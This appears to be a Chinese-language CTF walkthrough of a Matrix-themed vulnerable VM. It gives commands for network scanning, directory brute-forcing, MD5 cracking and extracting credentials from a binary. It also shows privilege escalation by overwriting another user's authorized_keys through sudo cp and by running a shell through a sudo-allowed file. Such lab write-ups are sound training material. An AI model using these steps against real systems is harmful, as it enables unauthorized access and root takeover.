@@ -1,0 +1,177 @@
+VMware双击打开，nat模式运行即可！ 
+
+--------------------------------------------
+--------------------------------------------
+1、nmap 192.168.253.0/24 -sP
+
+Nmap scan report for localhost (192.168.253.130)
+Host is up (0.0018s latency).
+
+
+--------------------------------------------
+--------------------------------------------
+2、nmap 192.168.253.130 -p- -A
+
+80/tcp   open  http    SimpleHTTPServer 0.6 (Python 2.7.14)
+|_http-server-header: SimpleHTTP/0.6 Python/2.7.14
+
+6464/tcp open  ssh     OpenSSH 7.7 (protocol 2.0)
+7331/tcp open  caldav  Radicale calendar and contacts server (Python BaseHTTPServer)
+
+
+
+--------------------------------------------
+--------------------------------------------
+3、web信息收集
+
+访问：
+http://192.168.253.130/
+
+
+dirb http://192.168.253.130/
+http://192.168.253.130/assets
+
+http://192.168.253.130/assets/img/Matrix_can-show-you-the-door.png
+发现张兔子的图片！
+
+图片查看没有隐写和有用的，但是图片命名发现目录：
+http://192.168.253.130/Matrix
+
+在该页面发现：静态
+<li><a href="k/">k/</a>    ---a href
+
+wget -r http://192.168.253.130/Matrix
+grep -R 'a href' * | less
+grep -R 'a href' *
+192.168.253.130/Matrix/n/e/o/6/4/index.html:<li><a href="secret.gz">secret.gz</a>
+发现文件！
+
+从目录Matrix的内容中，了解到必须正确组合字母数字才能继续：
+n/e/o/6/4
+
+mv /root/Downloads/secret.gz .
+
+
+--------------------------------------------
+--------------------------------------------
+4、MD5解密+枚举
+
+file secret.gz 
+secret.gz: ASCII text
+cat secret.gz              
+admin:76a2173be6393254e72ffa4d6df1030a
+
+https://crackstation.net/
+破解密码：passwd
+
+
+
+http://192.168.253.130:7331
+admin
+passwd
+成功登录！
+
+
+目录爆破！
+dirb http://192.168.253.130:7331/ -u admin:passwd
+
+http://192.168.253.130:7331/robots.txt   ---Disallow: /data/
+http://192.168.253.130:7331/assets
+http://192.168.253.130:7331/data
+
+
+mv /root/Downloads/data .
+
+
+--------------------------------------------
+--------------------------------------------
+5、逆向分析-Radare2
+
+Radare2简介：
+https://baijiahao.baidu.com/s?id=1740466321042811471&wfr=spider&for=pc
+
+137 0x000014d2 0x004032d2 16  34   .text   utf16le guest:7R1n17yN30
+
+
+ssh guest@192.168.253.130 -p 6464 -t bash
+
+sudo -l
+User guest may run the following commands on matrix:
+    (root) NOPASSWD: /usr/lib64/xfce4/session/xfsm-shutdown-helper
+    (trinity) NOPASSWD: /bin/cp
+
+生成一个ssh密钥并替换trinity用户的现有密钥：
+
+
+--------------------------------------------
+--------------------------------------------
+6、cp ssh rsa提权
+
+
+guest@matrix:~$ ssh-keygen
+cat /home/guest/.ssh/id_rsa.pub
+cp id_rsa.pub /home/guest
+sudo -u trinity /bin/cp ./id_rsa.pub /home/trinity/.ssh/authorized_keys
+ssh trinity@127.0.0.1 -i /.ssh/id_rsa -p 6464
+7R1n17yN30
+
+
+--------------------------------------------
+--------------------------------------------
+7、oracle文件提权
+
+sudo -l
+User trinity may run the following commands on matrix:
+    (root) NOPASSWD: /home/trinity/oracle
+
+cd /home/trinity/
+echo "/bin/sh" > oracle
+chmod +x oracle
+sudo ./oracle
+id
+uid=0(root) gid=0(root) groups=0(root)
+
+
+
+8、拓展小技巧
+
+john 1 --format=RAW-MD5
+passwd           (admin)
+
+
+二进制程序通常会以Unicode宽字符方式存储：
+一般用：--encoding={b,l}
+
+strings data --encoding={b,l}
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
